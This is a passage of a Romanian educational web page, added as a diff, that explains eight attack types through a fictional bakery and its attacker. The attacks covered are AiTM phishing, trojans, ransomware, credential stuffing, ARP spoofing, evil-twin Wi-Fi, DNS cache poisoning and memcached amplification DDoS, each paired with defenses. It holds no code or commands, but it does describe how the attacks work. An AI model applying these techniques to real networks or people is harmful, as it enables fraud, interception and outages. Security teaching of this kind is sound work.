@@ -1,0 +1,652 @@
+<!DOCTYPE html>
+<html lang="ro">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Vulnerabilități și atacuri — cursul</title>
+<style>
+*{box-sizing:border-box}
+html{background:var(--background);color:var(--on-background);font:17px/1.6 var(--font-body,system-ui,sans-serif);-webkit-text-size-adjust:100%}
+html[data-motion="full"]{scroll-behavior:smooth}
+html[data-motion="off"] *{transition:none!important;animation:none!important}
+html[data-motion="reduced"] *{transition-duration:.15s!important}
+body{margin:0;padding:0 16px 24px;overflow-x:hidden}
+main{max-width:840px;margin:0 auto}
+h1,h2,h3{font-family:var(--font-display,system-ui,sans-serif);line-height:1.25}
+h1{font-size:30px;margin:24px 0 4px;color:var(--primary)}
+h2{font-size:22px;margin:0 0 12px;color:var(--primary)}
+h3{font-size:18px;margin:4px 0 10px}
+p{margin:0 0 12px}
+.sub{font-size:15px;opacity:.85;margin:0 0 16px}
+.small{font-size:14px;opacity:.85;margin:10px 0 0}
+.lbl{font-size:14px;margin:10px 0 0}
+a{color:var(--primary)}
+code{font-family:var(--font-mono,monospace);font-size:15px;background:color-mix(in srgb,var(--primary) 14%,transparent);padding:1px 5px;border-radius:5px;overflow-wrap:anywhere}
+.card{background:var(--surface);color:var(--on-surface);border:1px solid color-mix(in srgb,var(--primary) 25%,transparent);border-radius:12px;padding:16px;margin:16px 0}
+.card ul{margin:0;padding-left:20px}
+.card li{margin:4px 0}
+.kpis{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin:16px 0}
+.kpi{background:var(--surface);color:var(--on-surface);border-radius:12px;padding:12px;border:1px solid color-mix(in srgb,var(--primary) 20%,transparent)}
+.kpi b{display:block;font-size:24px;color:var(--accent);font-family:var(--font-mono,monospace);line-height:1.2}
+.kpi span{font-size:14px;line-height:1.35;display:block}
+button,input{font:inherit;font-size:15px;color:var(--on-surface)}
+button{min-height:48px;min-width:48px;padding:0 14px;border-radius:10px;border:1px solid color-mix(in srgb,var(--primary) 55%,transparent);background:color-mix(in srgb,var(--primary) 12%,var(--surface));cursor:pointer;transition:background .2s,opacity .2s}
+button[aria-pressed="true"]{background:var(--primary);color:var(--background);border-color:var(--primary)}
+input{min-height:48px;border-radius:10px;border:1px solid color-mix(in srgb,var(--primary) 45%,transparent);background:var(--background);color:var(--on-background);padding:0 10px;width:100%;font-family:var(--font-mono,monospace)}
+input[type=number]{width:120px}
+label.f{display:flex;flex-direction:column;font-size:14px;gap:4px}
+.row{display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin:10px 0}
+.toc{display:flex;flex-wrap:wrap;gap:8px;margin:16px 0 8px}
+.toc a{display:inline-flex;align-items:center;min-height:48px;padding:0 14px;border-radius:24px;background:var(--surface);color:var(--on-surface);text-decoration:none;font-size:15px;border:1px solid color-mix(in srgb,var(--primary) 30%,transparent)}
+section.ch{padding-top:28px;margin-top:12px;border-top:1px solid color-mix(in srgb,var(--on-background) 15%,transparent)}
+.num{font-family:var(--font-mono,monospace);font-size:14px;color:var(--accent);letter-spacing:.05em;margin:0 0 4px}
+.note{border-radius:10px;padding:12px 14px;margin:16px 0;font-size:16px}
+.note b{display:block;font-size:14px;letter-spacing:.06em;text-transform:uppercase;margin-bottom:4px}
+.note ul{margin:0;padding-left:20px}
+.note li{margin:4px 0}
+.retine{background:color-mix(in srgb,var(--primary) 12%,var(--surface));border-left:4px solid var(--primary);color:var(--on-surface)}
+.retine b{color:var(--primary)}
+.gresit{background:color-mix(in srgb,var(--accent) 10%,var(--surface));border-left:4px solid var(--accent);color:var(--on-surface)}
+.gresit b{color:var(--accent)}
+.fw{width:100%}
+svg{display:block;width:100%;overflow:visible}
+svg text{font-family:var(--font-mono,monospace);font-size:14px;fill:var(--on-surface)}
+.lk{stroke:color-mix(in srgb,var(--on-surface) 28%,transparent);stroke-width:2;fill:none}
+.nb{fill:var(--surface);stroke:var(--primary);stroke-width:1.5;transition:fill .3s}
+.nb.atk{stroke:var(--accent);stroke-dasharray:5 3}
+.nb.off{stroke-dasharray:3 4}
+.nb.own{fill:color-mix(in srgb,var(--accent) 32%,var(--surface));stroke:var(--accent);stroke-width:2.5}
+.pk rect{fill:var(--primary)}
+.pk.bad rect{fill:var(--accent)}
+.pk text{fill:var(--background);font-weight:700}
+.ctl button{padding:0 10px;font-size:14px}
+.legend{min-height:104px;font-size:16px;margin:8px 0 0;color:var(--accent)}
+ol.steps{font-size:15px;padding-left:22px;margin:10px 0 0}
+ol.steps li{margin:6px 0;opacity:.72}
+ol.steps li.past{opacity:.92}
+ol.steps li.cur{opacity:1;color:var(--accent)}
+.panel{background:color-mix(in srgb,var(--accent) 10%,var(--surface));border-radius:10px;padding:12px;margin-top:10px;font-size:16px;min-height:72px}
+.panel b{color:var(--accent)}
+pre{background:var(--background);color:var(--on-background);border:1px solid color-mix(in srgb,var(--primary) 30%,transparent);border-radius:10px;padding:12px;margin:8px 0 0;font-family:var(--font-mono,monospace);font-size:14px;line-height:1.5;white-space:pre-wrap;overflow-wrap:anywhere}
+pre mark{background:color-mix(in srgb,var(--accent) 35%,transparent);color:inherit;border-radius:3px}
+.stk{display:grid;gap:4px;font-family:var(--font-mono,monospace);font-size:14px;margin-top:8px}
+.stk .r{display:grid;grid-template-columns:1fr repeat(4,40px);gap:4px;align-items:center;line-height:1.25}
+.stk .c{height:40px;display:flex;align-items:center;justify-content:center;border-radius:6px;background:color-mix(in srgb,var(--on-surface) 8%,transparent);transition:background .15s}
+.stk .r.can .c{outline:1px dashed var(--primary)}
+.stk .r.ret span:first-child{color:var(--primary)}
+.stk .c.in{background:color-mix(in srgb,var(--primary) 35%,transparent)}
+.stk .c.over{background:var(--accent);color:var(--background);font-weight:700}
+.cfg h3{display:flex;justify-content:space-between;align-items:center;gap:8px;margin:0}
+.cfg p{font-size:15px;margin:8px 0 0}
+.grp{background:var(--surface);color:var(--on-surface);border-radius:12px;padding:14px;margin:10px 0;border:1px solid color-mix(in srgb,var(--primary) 25%,transparent)}
+.grp>b{color:var(--primary);display:block}
+.grp>span{font-size:15px}
+.grp .toc{margin:8px 0 0}
+.grp .toc a{background:var(--background);color:var(--on-background)}
+#quiz{width:100%;min-height:56px;font-size:18px;background:var(--accent);color:var(--background);border-color:var(--accent);margin:16px 0}
+ol.src li{margin:0;overflow-wrap:anywhere}
+ol.src a{display:block;min-height:48px;padding:12px 0}
+@media (min-width:600px){.kpis{grid-template-columns:repeat(4,1fr)}}
+</style>
+</head>
+<body>
+<main>
+
+<header>
+<h1>Vulnerabilități și atacuri</h1>
+<p class="sub">20 de atacuri, fiecare cu schema și animația lui, pe aceeași brutărie.</p>
+<p>Un atac reușit rareori e un singur truc. E un lanț: cineva păcălește un om, un program profită de un bug, un drept prea larg deschide restul. Cursul ia pe rând principalele vulnerabilități și tipuri de atac și le arată pe aceeași firmă: <b>Pâinea Bunicii</b>, o brutărie cu 12 angajați și un magazin online. Ioana e contabila, Radu e singurul om de IT, iar Mallory e atacatorul. La final vei ști cum funcționează fiecare atac, de ce funcționează și ce îl oprește.</p>
+<div class="kpis">
+ <div class="kpi"><b>3</b><span>proprietăți apărate: confidențialitate, integritate, disponibilitate</span></div>
+ <div class="kpi"><b>#1</b><span>Broken Access Control, în OWASP Top 10 din 2021</span></div>
+ <div class="kpi"><b>1,35 Tbps</b><span>DDoS-ul prin memcached asupra GitHub, 2018</span></div>
+ <div class="kpi"><b>10 / 10</b><span>scorul CVSS al lui Log4Shell</span></div>
+</div>
+</header>
+
+<h2>Cum cade Pâinea Bunicii</h2>
+<p>Animația arată tot lanțul, de la prima căutare pe LinkedIn până la nota de răscumpărare. Fiecare pas are un capitol al lui mai jos. Căsuțele colorate sunt mașinile deja compromise.</p>
+<div class="card fl" data-flow="main"><div class="fw"><svg role="img" aria-label="Animația lanțului unui atac asupra brutăriei"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><p class="legend" aria-live="polite"></p></div>
+<p>Câteva cuvinte folosite peste tot. O <b>vulnerabilitate</b> e o slăbiciune: un bug, o parolă implicită, un om grăbit. Un <b>exploit</b> e metoda care o folosește. <b>Amenințarea</b> e cineva care are motiv și mijloace, aici Mallory. Iar <b>triada CIA</b> spune ce apărăm: datele să le vadă doar cine trebuie, să nu fie schimbate pe ascuns și sistemul să meargă când e nevoie.</p>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0001 securitate-cibernetica-f-0002 securitate-cibernetica-f-0003 securitate-cibernetica-f-0004"><b>Reține</b><ul><li>Securitatea se judecă după triada CIA: confidențialitate (doar cine trebuie vede datele), integritate (nimeni nu le schimbă pe ascuns) și disponibilitate (sistemul merge când e nevoie de el).</li><li>Vulnerabilitatea e slăbiciunea, exploit-ul e metoda care o folosește, iar amenințarea e cineva cu motiv și mijloace. Riscul apare când cele trei se întâlnesc.</li><li>Vulnerabilitățile publice primesc un identificator CVE, de forma CVE-2021-44228, și un scor CVSS de la 0 la 10, care estimează cât de gravă e fiecare.</li><li>Modelul Cyber Kill Chain (Lockheed Martin, 2011) împarte un atac în 7 etape: recunoaștere, înarmare, livrare, exploatare, instalare, comandă și control, acțiuni asupra obiectivului.</li></ul></div>
+
+<nav class="toc" aria-label="Cuprins"><a href="#phish">1 · Phishing</a><a href="#mal">2 · Malware</a><a href="#ransom">3 · Ransomware</a><a href="#pass">4 · Parole</a><a href="#mitm">5 · MitM / ARP</a><a href="#wifi">6 · Evil twin</a><a href="#dns">7 · DNS spoofing</a><a href="#ddos">8 · DDoS</a><a href="#sqli">9 · SQL injection</a><a href="#xss">10 · XSS</a><a href="#csrf">11 · CSRF</a><a href="#cmd">12 · Command injection</a><a href="#bof">13 · Buffer overflow</a><a href="#idor">14 · Access control</a><a href="#sess">15 · Sesiuni</a><a href="#ssrf">16 · SSRF</a><a href="#misc">17 · Configurare</a><a href="#supply">18 · Supply chain</a><a href="#zday">19 · Zero-day</a><a href="#priv">20 · Escaladare</a><a href="#aparare">Apărare: configurări</a><a href="#recap">Recapitulare</a></nav>
+
+<section class="ch" id="phish"><p class="num">01 / 20</p><h2>Phishing: cel mai ușor de spart e omul</h2>
+<p>Un firewall verifică pachete. Nu verifică dacă Ioana are încredere într-un e-mail. Phishing-ul ocolește toată tehnica: un mesaj care pare de la bancă, de la un furnizor sau de la șef cere o parolă, un clic sau o plată.</p>
+<p>E ca hoțul care nu sparge ușa, ci sună la interfon și spune că e de la gaze.</p>
+<p>Mallory a văzut pe site că Pâinea Bunicii cumpără făină de la Morarul SRL. Îi trimite Ioanei un e-mail „Factură restantă – Morarul SRL”, cu un link spre pagina de login a băncii. Pagina e falsă, dar se comportă impecabil: trimite tot ce tastează Ioana, inclusiv codul primit prin SMS, la banca reală, și păstrează pentru Mallory sesiunea deschisă. Tehnica se numește <b>adversary-in-the-middle</b>: pagina falsă stă între victimă și site-ul real.</p>
+<div class="card fl" data-flow="phish"><div class="fw"><svg role="img" aria-label="Schema atacului: Phishing"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Chei FIDO2 sau passkeys pentru conturile importante: semnătura nu merge pe alt domeniu.</li><li>Plățile și schimbările de cont bancar se confirmă pe alt canal, la un număr de telefon știut dinainte.</li><li>SPF, DKIM și DMARC pe domeniul firmei, ca expeditorii falsificați să fie respinși.</li><li>Raportarea rapidă e lăudată, nu greșeala pedepsită: un e-mail raportat în 5 minute salvează colegii.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0005 securitate-cibernetica-f-0006 securitate-cibernetica-f-0007 securitate-cibernetica-f-0008"><b>Reține</b><ul><li>Phishing-ul e un mesaj care se dă drept o sursă de încredere ca să te facă să dai o parolă, să deschizi un fișier sau să plătești. Atacă omul, nu calculatorul.</li><li>Spear phishing-ul e făcut pe măsură pentru o singură persoană, cu nume, colegi și detalii reale adunate dinainte, de pe LinkedIn sau de pe site-ul firmei.</li><li>Mesajele de phishing apasă pe aceleași pârghii: urgență, autoritate, frică sau câștig. „Contul se închide în 24 de ore” e scris ca să acționezi înainte să gândești.</li><li>Un cod prin SMS sau din aplicație poate fi cerut de o pagină falsă și retransmis pe loc site-ului real. Cheile FIDO2 și passkeys rezistă, pentru că semnătura e legată de domeniul adevărat.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Văd lacătul, deci site-ul e sigur.” Lacătul spune doar că legătura e criptată. Și pagina falsă are un certificat valid, pentru domeniul ei.</div>
+</section>
+
+<section class="ch" id="mal"><p class="num">02 / 20</p><h2>Malware: virusul are nevoie de tine, viermele nu</h2>
+<p><b>Malware</b> e orice program scris ca să facă rău. Trei familii vechi se deosebesc prin felul în care ajung la tine: virusul se agață de un fișier și așteaptă să-l deschizi, viermele caută singur următoarea mașină, iar troianul îți cere politicos să-l instalezi.</p>
+<p>Virusul e un bilet otrăvit care așteaptă să fie citit. Viermele e o molimă care sare de la om la om. Troianul e un cadou cu surpriză.</p>
+<p>Atașamentul primit de Ioana se numește <code>factura.pdf.exe</code>. Pe ecranul ei apare <code>factura.pdf</code>, cu o iconiță de PDF desenată de Mallory. Când îl deschide, se instalează un troian. Din același pachet pornește un vierme care caută în rețeaua brutăriei calculatoare nepatch-uite.</p>
+<div class="card fl" data-flow="mal"><div class="fw"><svg role="img" aria-label="Schema atacului: Malware"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Extensiile de fișier vizibile în Windows.</li><li>Patch-uri la zi: viermii trăiesc din servicii nepatch-uite.</li><li>EDR, care urmărește comportamentul, nu doar semnăturile.</li><li>Utilizatorii lucrează fără drepturi de administrator.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0009 securitate-cibernetica-f-0010 securitate-cibernetica-f-0011 securitate-cibernetica-f-0012"><b>Reține</b><ul><li>Un virus se atașează unui program sau document și se răspândește doar când cineva îl rulează. Un vierme (worm) se copiază singur prin rețea, fără niciun clic.</li><li>Viermele Morris, lansat în noiembrie 1988, a infectat în jur de 6.000 de calculatoare, cam o zecime din internetul de atunci, după estimările vremii. Autorul a fost primul condamnat după legea americană a fraudei informatice.</li><li>Un troian (Trojan horse) arată ca un program util, dar are o funcție ascunsă. Nu se răspândește singur: victima îl instalează de bunăvoie.</li><li>Windows ascunde implicit extensiile cunoscute, așa că „factura.pdf.exe” apare ca „factura.pdf”. Dubla extensie e unul dintre cele mai vechi moduri de a livra un troian.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Am antivirus, deci sunt protejat.” Semnăturile prind malware-ul cunoscut. Un troian făcut special pentru tine poate trece.</div>
+</section>
+
+<section class="ch" id="ransom"><p class="num">03 / 20</p><h2>Ransomware: îți ține datele ostatice, apoi amenință că le arată lumii</h2>
+<p>Ransomware-ul criptează fișierele cu o cheie pe care doar atacatorul o are, apoi cere răscumpărare, de obicei în criptomonede. Criptarea e corectă matematic: fără cheie, fișierele nu se mai recuperează.</p>
+<p>E ca și cum cineva ți-ar încuia casa cu lacătul lui și ți-ar lăsa un bilet cu prețul cheii. Varianta modernă: înainte să încuie, îți fotografiază toate actele.</p>
+<p>La Pâinea Bunicii, Mallory copiază întâi facturile și datele angajaților. Abia apoi pornește criptarea pe serverul de fișiere și pe discul de backup conectat permanent. Rămâne intactă doar copia de pe discul pe care Radu îl duce acasă în fiecare vineri.</p>
+<div class="card fl" data-flow="ransom"><div class="fw"><svg role="img" aria-label="Schema atacului: Ransomware"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Regula 3-2-1, cu o copie offline sau imutabilă.</li><li>Restaurarea se exersează, nu doar backup-ul.</li><li>PC-urile nu au drept de scriere direct pe backup.</li><li>MFA pe orice acces de la distanță: VPN, RDP, e-mail.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0013 securitate-cibernetica-f-0014 securitate-cibernetica-f-0015"><b>Reține</b><ul><li>Ransomware-ul criptează fișierele victimei și cere bani pentru cheie. Grupările moderne fură întâi datele, apoi amenință că le publică: dubla extorcare.</li><li>WannaCry (mai 2017) s-a răspândit ca vierme prin SMBv1, cu exploit-ul EternalBlue. Microsoft publicase patch-ul MS17-010 cu aproape două luni înainte.</li><li>Apărarea de bază e regula backup 3-2-1: trei copii, pe două tipuri de suport, una în afara locației. O copie trebuie să fie offline sau imutabilă, altfel e criptată și ea.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Plătim și gata.” Plata nu garantează cheia, finanțează următorul atac, iar datele furate rămân la atacator.</div>
+</section>
+
+<section class="ch" id="pass"><p class="num">04 / 20</p><h2>Parolele cad prin refolosire mai des decât prin ghicit</h2>
+<p>Există două feluri de a ataca o parolă. <b>Online</b>, încerci la ușa site-ului, care te poate încetini sau bloca. <b>Offline</b>, ai furat deja baza de date cu hash-uri și încerci pe calculatorul tău, fără nicio limită în afară de viteza hash-ului.</p>
+<p>Un <b>hash</b> e o funcție într-un singur sens: din parolă îl calculezi ușor, din el înapoi nu se poate. E ca o friptură: din carne o faci, din friptură carne nu mai iese. <b>Salt-ul</b> e un condiment diferit la fiecare porție: două parole identice dau rezultate diferite.</p>
+<p>Ioana folosea <code>Paine2019</code> și pe un forum de rețete. Forumul a fost spart, iar perechea ei e acum într-o listă cu milioane de perechi. Mallory nu ghicește nimic: încearcă lista pe magazinul brutăriei.</p>
+<div class="card fl" data-flow="pass"><div class="fw"><svg role="img" aria-label="Schema atacului: Parole"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+<div class="card"><h3>Simulator: cât rezistă o parolă la brute force</h3>
+<label class="f">Lungimea parolei <input id="pw-len" type="number" min="4" max="24" value="8" inputmode="numeric"></label>
+<p class="lbl">Alfabetul</p><div class="row" id="pw-cs"><button data-v="10" aria-pressed="false">cifre</button><button data-v="26" aria-pressed="false">a–z</button><button data-v="62" aria-pressed="true">a–z A–Z 0–9</button><button data-v="94" aria-pressed="false">+ simboluri</button></div>
+<p class="lbl">Atacul</p><div class="row" id="pw-sp"><button data-v="1e11" aria-pressed="true">offline, MD5 pe GPU</button><button data-v="1000" aria-pressed="false">offline, bcrypt</button><button data-v="0.0833" aria-pressed="false">online, 5 pe minut</button></div>
+<div class="panel" id="pw-out" aria-live="polite"></div>
+<p class="small">Vitezele sunt ordine de mărime pentru un GPU de top: MD5 aproximativ 10<sup>11</sup> încercări pe secundă, bcrypt cu cost 12 aproximativ 10<sup>3</sup>. O parolă din listele scurse cade în primele secunde, oricât de lungă ar fi.</p></div>
+<div class="card"><h3>Cum te aperi</h3><ul><li>Manager de parole: o parolă unică și lungă pentru fiecare site.</li><li>MFA, ideal FIDO2.</li><li>Pe server: verificare contra listelor de parole compromise, limitarea încercărilor, alertă la login-uri din multe IP-uri.</li><li>Hash-uri Argon2id sau bcrypt, cu salt unic.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0016 securitate-cibernetica-f-0017 securitate-cibernetica-f-0018 securitate-cibernetica-f-0019 securitate-cibernetica-f-0020"><b>Reține</b><ul><li>Brute force încearcă toate combinațiile; atacul de dicționar încearcă întâi parolele probabile. Fiecare caracter în plus înmulțește numărul de combinații cu mărimea alfabetului.</li><li>Credential stuffing încearcă pe alte site-uri perechile e-mail–parolă scurse dintr-o breșă. Funcționează pentru că oamenii refolosesc aceeași parolă.</li><li>Password spraying încearcă o singură parolă comună, ca „Primavara2024!”, pe sute de conturi. Rămâne sub pragul de blocare, care se numără per cont.</li><li>Serverul nu ține parolele, ci hash-uri cu salt, făcute cu un algoritm lent: bcrypt, scrypt sau Argon2. Salt-ul unic face inutile tabelele precalculate (rainbow tables).</li><li>NIST SP 800-63B recomandă parole lungi, verificate contra listelor de parole compromise, și renunțarea la schimbarea periodică forțată și la regulile de compoziție.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„P@r0la! e mai sigură decât o frază lungă.” Substituțiile previzibile sunt încercate primele. Lungimea contează mai mult: patru cuvinte alese la întâmplare bat opt caractere complicate.</div>
+</section>
+
+<section class="ch" id="mitm"><p class="num">05 / 20</p><h2>Man-in-the-Middle: ARP îl crede pe oricine</h2>
+<p>În rețeaua locală, calculatoarele își trimit cadrele după adresa MAC. Ca să afle MAC-ul routerului 192.168.1.1, PC-ul întreabă prin <b>ARP</b> (Address Resolution Protocol): „cine are 192.168.1.1?”. Răspunsul e crezut fără nicio verificare, chiar și unul pe care nu l-a cerut.</p>
+<p>E ca un bloc fără portar, unde oricine poate lipi pe ușa ta un bilet: „coletele pentru apartamentul 12 se lasă la apartamentul 7”.</p>
+<p>Mallory se conectează la priza din sala de așteptare a brutăriei. Îi spune PC-ului Ioanei (192.168.1.23) că routerul e el și îi spune routerului că Ioana e el. Tot traficul trece prin laptopul lui, care îl retrimite, ca nimeni să nu observe vreo întrerupere.</p>
+<div class="card fl" data-flow="mitm"><div class="fw"><svg role="img" aria-label="Schema atacului: MitM / ARP"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>DHCP snooping și Dynamic ARP Inspection pe switch (configurarea e la capitolul Apărare).</li><li>TLS peste tot și HSTS.</li><li>802.1X pe porturi: o priză nu dă acces la rețea fără autentificare.</li><li>Porturile nefolosite sunt oprite.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0021 securitate-cibernetica-f-0022 securitate-cibernetica-f-0023 securitate-cibernetica-f-0024"><b>Reține</b><ul><li>În Man-in-the-Middle, atacatorul stă pe drumul dintre două părți, citește și poate modifica traficul, iar fiecare parte crede că vorbește direct cu cealaltă.</li><li>ARP leagă o adresă IP de o adresă MAC și nu are autentificare: orice stație poate anunța „192.168.1.1 sunt eu”. Asta e ARP spoofing, numit și ARP poisoning.</li><li>Pe switch-urile Cisco, DHCP snooping învață perechile IP–MAC legitime, iar Dynamic ARP Inspection aruncă răspunsurile ARP care nu se potrivesc cu ele.</li><li>TLS anulează majoritatea MitM-urilor: atacatorul vede doar trafic criptat și nu poate arăta un certificat valid pentru domeniu. HSTS împiedică retrogradarea la HTTP.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Rețeaua internă e de încredere.” Oricine are un cablu sau Wi-Fi în ea poate face ARP spoofing. Tratează rețeaua locală ca pe internet.</div>
+</section>
+
+<section class="ch" id="wifi"><p class="num">06 / 20</p><h2>Evil twin: telefonul recunoaște rețelele după nume</h2>
+<p>Un telefon ține minte rețelele Wi-Fi după <b>SSID</b>, adică după nume. Când vede din nou „Cafenea_Centru”, se conectează singur. Nu are cum să știe că acum emite altcineva.</p>
+<p>E ca un chelner care poartă uniforma restaurantului, dar ia comanda pentru alt local.</p>
+<p>Radu lucrează vinerea dintr-o cafenea. Mallory stă la masa de alături, cu un punct de acces portabil numit tot „Cafenea_Centru” și cu semnal mai puternic. Trimite cadre de deautentificare falsificate: telefonul lui Radu cade de pe rețeaua reală și se reconectează la cea mai puternică, a lui Mallory.</p>
+<div class="card fl" data-flow="wifi"><div class="fw"><svg role="img" aria-label="Schema atacului: Evil twin"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>VPN pe orice rețea publică.</li><li>WPA3, cu 802.11w (PMF) obligatoriu.</li><li>Rețeaua firmei pe WPA2/WPA3-Enterprise, cu certificatul serverului verificat.</li><li>Telefoanele nu se conectează automat la rețele deschise.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0025 securitate-cibernetica-f-0026 securitate-cibernetica-f-0027"><b>Reține</b><ul><li>Un evil twin e un punct de acces fals cu același nume (SSID) ca rețeaua reală. Telefoanele se conectează automat la rețelele pe care le cunosc după nume.</li><li>Cadrele de deautentificare Wi-Fi nu erau autentificate, așa că atacatorul poate deconecta clienții de la rețeaua reală. 802.11w (PMF), obligatoriu în WPA3, protejează aceste cadre.</li><li>Într-o rețea WPA2-Personal, oricine știe parola poate ridica un punct de acces identic. WPA2/WPA3-Enterprise, cu certificatul serverului verificat, îl demască.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Rețeaua are parolă, deci e sigură.” Parola de pe tabla cafenelei o știe și Mallory.</div>
+</section>
+
+<section class="ch" id="dns"><p class="num">07 / 20</p><h2>DNS spoofing: adresa corectă, destinația greșită</h2>
+<p>DNS traduce nume în adrese IP. PC-ul Ioanei întreabă <b>resolver-ul</b> firmei (serverul care caută în numele ei), resolver-ul întreabă serverul <b>autoritar</b> (cel care știe răspunsul oficial pentru domeniu) și ține răspunsul minte o vreme, în cache. Dacă în cache intră un răspuns fals, toți cei care întreabă după aceea primesc adresa greșită.</p>
+<p>E ca o carte de telefon a blocului în care cineva a lipit, peste numărul băncii, numărul lui.</p>
+<p>Ioana tastează corect <code>banca.example</code>. Mallory bombardează resolver-ul brutăriei cu răspunsuri false, fiecare cu alt ID de cerere. Unul nimerește ID-ul și ajunge înaintea răspunsului real. Timp de o oră, toată brutăria ajunge la 198.51.100.66, adresa lui Mallory.</p>
+<div class="card fl" data-flow="dns"><div class="fw"><svg role="img" aria-label="Schema atacului: DNS spoofing"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+
+<div class="card"><h3>Cum te aperi</h3><ul><li>Port sursă aleator la fiecare cerere (implicit în resolver-ele de azi).</li><li>Resolver care validează DNSSEC.</li><li>HTTPS: pagina falsă nu poate arăta certificatul băncii.</li><li>DNS over HTTPS sau TLS spre un resolver de încredere, pe rețele străine.</li></ul></div>
+<div class="note retine" data-fact-ids="securitate-cibernetica-f-0028 securitate-cibernetica-f-0029 securitate-cibernetica-f-0030"><b>Reține</b><ul><li>DNS spoofing face ca un nume, de exemplu banca.example, să ducă la adresa IP a atacatorului. Victima tastează adresa corectă și tot ajunge pe pagina falsă.</li><li>Cache poisoning: atacatorul trimite unui resolver răspunsuri false și ghicește ID-ul de 16 biți al cererii. În 2008, Dan Kaminsky a arătat o metodă care făcea atacul practic.</li><li>Remediul din 2008 a fost un port sursă aleator la fiecare cerere, care face ghicitul de zeci de mii de ori mai greu. DNSSEC rezolvă problema de fond: răspunsurile vin semnate.</li></ul></div>
+<div class="note gresit"><b>Greșeală frecventă</b>„Dacă am tastat adresa corect, sunt pe site-ul corect.” DNS-ul poate minți. Certificatul TLS confirmă domeniul.</div>
+</section>
+
+<section class="ch" id="ddos"><p class="num">08 / 20</p><h2>DDoS: nu sparge nimic, doar umple țeava</h2>
+<p><b>DoS</b> (denial of service) epuizează o resursă, ca serviciul să nu mai răspundă. <b>DDoS</b> face asta din mii de surse deodată, de obicei dintr-o <b>botnet</b>: mii de dispozitive compromise care ascultă de același stăpân.</p>
+<p>SYN flood e ca o mie de oameni care sună la brutărie, cer să li se pună deoparte o pâine și închid. Rafturile se umplu cu comenzi care nu vor fi ridicate. Amplificarea e ca o scrisoare de o pagină trimisă unei biblioteci, cu adresa altcuiva ca expeditor, în care ceri catalogul complet.</p>
+<p>În săptămâna dinaintea Paștelui, magazinul online primește cele mai multe comenzi. Mallory închiriază o botnet și trimite cereri mici către servere memcached expuse, cu IP-ul sursă 203.0.113.10, al magazinului. Răspunsurile, de zeci de mii de ori mai mari, îngroapă legătura magazinului.</p>
+<div class="card fl" data-flow="ddos"><div class="fw"><svg role="img" aria-label="Schema atacului: DDoS"></svg></div><div class="row ctl"><button>Pauză</button><button>Pas următor</button><button>De la capăt</button></div><ol class="steps"></ol></div>
+<div class="card"><h3>Simulator: amplificare</h3>
+<label class="f">Banda lui Mallory (Mbps) <input id="amp-up" type="number" min="1" max="10000" value="100" inputmode="numeric"></label>
+<div class="row" id="amp-p"><button data-v="54" aria-pressed="true">DNS</button><button data-v="30.8" aria-pressed="false">SSDP</button><button data-v="556.9" aria-pressed="false">NTP</button><button data-v="51000" aria-pressed="false">memcached</button></div>
+<div class="panel" id="amp-out" aria-live="polite"></div>
+<p class="small">Factorii sunt maximele estimate de CISA (alerta TA14-017A). În practică depind de fiecare server reflector.</p></div>
+<div class="card"><h3>Cum te aperi</h3><ul><li>Protecție DDoS la furnizor sau CDN: volumul e absorbit înainte să ajungă la legătura ta.</li><li>BCP 38 la furnizorii de internet: fără IP sursă falsificat, fără reflexie.</li><li>SYN cookies activate pe servere.</li><li>Servicii UDP (memcached, NTP, DNS deschis) neexpuse pe internet fără motiv.</li></ul></div>
